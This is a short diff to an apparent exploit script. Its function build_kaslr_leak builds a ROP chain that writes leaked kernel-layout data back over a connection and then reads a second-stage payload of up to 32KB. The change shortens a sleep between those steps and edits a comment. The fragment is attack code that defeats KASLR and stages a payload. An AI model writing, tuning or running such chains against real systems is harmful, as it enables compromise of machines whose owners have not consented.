@@ -67,8 +67,8 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rsi(0)              # → rtm_buf (leaked data)
     r.call_lk('write')
 
-    # ── usleep(5s) → ensure TCP delivers full payload ──
-    r.sleep(5000000)
+    # Give the host time to queue the complete bootstrap before read().
+    r.sleep(100000)
 
     # ── read(conn_fd, payload_dest, 0x8000) → payload (up to 32KB) ──
     r.nop()
